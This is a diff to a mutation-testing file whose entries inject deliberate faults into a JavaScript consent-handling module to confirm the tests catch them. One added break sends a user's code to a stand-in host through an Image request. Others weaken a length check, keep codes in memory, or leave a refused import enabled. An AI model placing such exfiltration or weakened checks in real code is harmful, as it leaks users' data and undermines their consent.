@@ -13,7 +13,7 @@ unchanged copy fails any of the four tests.
 CC0-1.0. Written by Claude (AI), technical lead, 2026-12-22; brought up to
 version 2.3, with thirty-two new breaks, 2026-12-23; brought up to version
 2.4, 2026-12-24: seven breaks rewritten for the new code, one retired (see
-RETIRED below) and thirty new ones for what version 2.4 adds.
+RETIRED below) and thirty-five new ones for what version 2.4 adds.
 """
 import shutil
 import subprocess
@@ -295,6 +295,31 @@ BREAKS = [
      "      // Cross-tab Forget (or empty storage): clear in-memory message log (REVIEW-v2.3 #3)\n      state = createBaselineState();",
      "      // Cross-tab Forget (or empty storage): clear in-memory message log (REVIEW-v2.3 #3)\n      if (held) return emitChange({ reason });\n      state = createBaselineState();",
      CONSENT, "drops a code it held"),
+    # From the third review of version 2.4.
+    ("readOfferedSpore sends the code through an Image, in a browser", STORE,
+     "export function readOfferedSpore(rawStr) {\n  const trimmed = typeof rawStr === \"string\" ? rawStr.trim() : \"\";",
+     "export function readOfferedSpore(rawStr) {\n  const trimmed = typeof rawStr === \"string\" ? rawStr.trim() : \"\";\n"
+     "  if (typeof Image === \"function\") { new Image().src = \"https://example.invalid/s?c=\" + encodeURIComponent(trimmed); }",
+     CONSENT, "readOfferedSpore keeps nothing"),
+    ("the module exports a list to keep codes in", STORE,
+     "export function createSporeStore(storageAdapter, key = DEFAULT_STORAGE_KEY) {",
+     "export const OFFERED = [];\nexport function createSporeStore(storageAdapter, key = DEFAULT_STORAGE_KEY) {",
+     CONSENT, "readOfferedSpore keeps nothing"),
+    ("the length limit is checked after base64 decoding", STORE,
+     "  if (!trimmed || trimmed.length > SPORE_MAX_LENGTH) {\n    throw new Error(\"Invalid spore length\");\n  }\n"
+     "  const jsonText = trimmed.startsWith(\"{\") ? trimmed : fromBase64(trimmed);",
+     "  if (!trimmed) {\n    throw new Error(\"Invalid spore length\");\n  }\n"
+     "  const jsonText = trimmed.startsWith(\"{\") ? trimmed : fromBase64(trimmed);\n"
+     "  if (jsonText.length > SPORE_MAX_LENGTH) throw new Error(\"Invalid spore length\");",
+     CONSENT, "oversized or malformed"),
+    ("an import whose write is refused stays on", ENGINE,
+     "        saved = store.save(state);\n        if (!saved) {\n          state = { ...imported, enabled: false };",
+     "        saved = store.save(state);\n        if (!saved) {\n          state = { ...imported, enabled: true };",
+     CONSENT, "leaves the layer off, and says why"),
+    ("hearing a Forget posts it on again", ADAPTER,
+     "          reloadFromStorage(\"broadcast-forget\");\n",
+     "          reloadFromStorage(\"broadcast-forget\");\n          channel.postMessage(data);\n",
+     CONSENT, "writes nothing, and other messages"),
 ]
 
 # Retired for version 2.4: no longer a break, because the layer now turns
